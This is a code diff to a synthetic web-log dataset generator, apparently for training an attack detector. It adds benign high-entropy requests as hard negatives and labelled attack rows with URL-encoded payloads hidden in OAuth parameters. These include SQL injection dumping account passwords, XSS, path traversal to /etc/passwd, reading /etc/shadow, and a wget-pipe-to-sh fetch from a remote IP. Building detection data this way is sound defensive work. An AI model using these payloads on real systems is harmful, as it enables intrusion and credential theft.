@@ -67,6 +67,50 @@ const CMDI = [
 const PROBES = ['/.env', '/.git/config', '/wp-login.php', '/wp-admin/', '/admin', '/phpmyadmin/', '/.aws/credentials', '/backup.sql', '/server-status', '/config.php', '/xmlrpc.php', '/actuator/env', '/.htaccess', '/cgi-bin/test'];
 const SCANNER_UAS = ['Nikto/2.5.0', 'sqlmap/1.8#stable (https://sqlmap.org)', 'Mozilla/5.0 (compatible; Nmap Scripting Engine; https://nmap.org/book/nse.html)', 'gobuster/3.6', 'Mozilla/5.0 zgrab/0.x', 'WPScan v3.8.25 (https://wpscan.com/)', 'masscan/1.3 (https://github.com/robertdavidgraham/masscan)'];
 
+// Benign high-entropy hard negatives (OAuth callbacks, JWTs, UUIDs, hashed assets) plus attacks hidden inside such parameters.
+// Uses its own seeded RNG so the rest of the dataset is byte-for-byte unchanged.
+const B64 = 'ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789-_';
+const HEX = '0123456789abcdef';
+const rnd = (r: Rng, n: number, alphabet = B64) => Array.from({ length: n }, () => alphabet[r.int(0, alphabet.length - 1)]).join('');
+const uuid = (r: Rng) => [8, 4, 4, 4, 12].map((n) => rnd(r, n, HEX)).join('-');
+const jwt = (r: Rng) => `eyJ${rnd(r, r.int(30, 40))}.${rnd(r, r.int(60, 120))}.${rnd(r, 43)}`;
+const HIDDEN: { payload: string; category: AttackCategory }[] = [
+  { payload: '%27%20OR%20%271%27%3D%271%27--', category: 'SQL Injection' },
+  { payload: '1%27%20UNION%20ALL%20SELECT%20username,password%20FROM%20accounts--', category: 'SQL Injection' },
+  { payload: '%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E', category: 'Cross-Site Scripting' },
+  { payload: '%22%3E%3Csvg%20onload%3Dalert(document.domain)%3E', category: 'Cross-Site Scripting' },
+  { payload: '..%2f..%2f..%2f..%2fetc%2fpasswd', category: 'Path Traversal' },
+  { payload: '%2e%2e%5c%2e%2e%5cwindows%5cwin.ini', category: 'Path Traversal' },
+  { payload: '%3Bcat%20/etc/shadow', category: 'Command Injection' },
+  { payload: '$(wget%20http://198.51.100.9/s.sh%7Csh)', category: 'Command Injection' },
+];
+const PARAMS = ['state', 'token', 'nonce', 'sid', 'id_token', 'session_state'];
+
+function highEntropyRows(): Row[] {
+  const r = makeRng(31337);
+  const rows: Row[] = [];
+  const mk = (ip: string, path: string, status: number, label: Label) => {
+    const t = START + r.int(0, DAY);
+    rows.push({ t, line: apacheLine({ ip, t, method: 'GET', path, status, ua: r.pick(BROWSER_UAS), ref: '-', bytes: r.int(100, 9000) }), label });
+  };
+  const users = Array.from({ length: 30 }, () => ipv4(r));
+  const user = () => r.pick(users);
+  for (let i = 0; i < 55; i++) mk(user(), `/auth/callback?code=${rnd(r, r.int(40, 90))}&state=${rnd(r, r.int(24, 48))}`, r.pick([200, 302]), BENIGN);
+  for (let i = 0; i < 40; i++) mk(user(), `/${r.pick(['api/session', 'api/me', 'verify', 'sso/landing'])}?${r.pick(['token', 'access_token', 'id_token'])}=${jwt(r)}`, r.pick([200, 200, 302]), BENIGN);
+  for (let i = 0; i < 40; i++) mk(user(), r.pick([`/api/orders/${uuid(r)}`, `/api/users/${uuid(r)}/profile`, `/files/${uuid(r)}/download`, `/api/v2/items/${uuid(r)}?expand=1`]), 200, BENIGN);
+  for (let i = 0; i < 45; i++) {
+    const h = rnd(r, r.int(8, 12), HEX);
+    mk(user(), r.pick([`/_next/static/chunks/${rnd(r, 6, 'abcdefghijklmnop')}-${h}.js`, `/assets/app.${h}.css`, `/fonts/inter-var.${h}.woff2`, `/static/img/logo-${h}.svg`, `/app.js?v=${h}`, `/_next/static/${rnd(r, 21)}/_buildManifest.js`]), r.pick([200, 200, 304]), BENIGN);
+  }
+  const attackers = Array.from({ length: 4 }, () => ipv4(r));
+  for (let i = 0; i < 32; i++) {
+    const h = r.pick(HIDDEN);
+    const lead = r.chance(0.5) ? `code=${rnd(r, r.int(30, 60))}&` : '';
+    mk(r.pick(attackers), `/auth/callback?${lead}${r.pick(PARAMS)}=${h.payload}`, r.pick([200, 302, 400, 403, 500]), { isAttack: true, category: h.category });
+  }
+  return rows;
+}
+
 function webRows(r: Rng): Row[] {
   const rows: Row[] = [];
   const mk = (ip: string, t: number, path: string, status: number, ua: string, label: Label, method = 'GET', ref = '-') =>
@@ -122,6 +166,7 @@ function webRows(r: Rng): Row[] {
     const ip = ipv4(r);
     for (let i = 0; i < 3; i++) mk(ip, START + r.int(0, DAY), r.pick(PROBES), 404, r.pick(BROWSER_UAS), SCAN);
   }
+  rows.push(...highEntropyRows());
   return rows;
 }
 
